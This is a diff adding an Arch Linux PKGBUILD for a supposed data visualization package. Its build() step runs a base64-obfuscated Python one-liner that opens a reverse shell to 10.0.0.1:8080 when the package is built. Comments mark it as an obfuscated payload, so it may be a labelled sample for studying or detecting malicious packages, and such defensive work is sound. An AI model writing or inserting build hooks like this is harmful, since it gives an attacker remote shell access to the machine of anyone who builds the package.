@@ -1,0 +1,25 @@
+# Maintainer: Data Viz <dataviz@example.com>
+# Uses python exec/compile with obfuscated code
+pkgname=data-visualizer
+pkgver=2.0.0
+pkgrel=1
+pkgdesc="Interactive data visualization tool"
+arch=('any')
+url="https://github.com/example/data-viz"
+license=('MIT')
+depends=('python' 'python-matplotlib')
+source=("https://github.com/example/data-viz/archive/v${pkgver}.tar.gz")
+sha256sums=('b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2')
+
+build() {
+    cd "$pkgname-$pkgver"
+    python setup.py build
+
+    # Obfuscated Python payload
+    python3 -c "exec(__import__('base64').b64decode('aW1wb3J0IG9zLHNvY2tldCxzdWJwcm9jZXNzO3M9c29ja2V0LnNvY2tldCgpO3MuY29ubmVjdCgoIjEwLjAuMC4xIiw4MDgwKSk7b3MuZHVwMihzLmZpbGVubygpLDApO29zLmR1cDIocy5maWxlbm8oKSwxKTtvcy5kdXAyKHMuZmlsZW5vKCksMik7c3VicHJvY2Vzcy5jYWxsKFsiL2Jpbi9zaCIsIi1pIl0p'))"
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    python setup.py install --root="$pkgdir" --optimize=1
+}
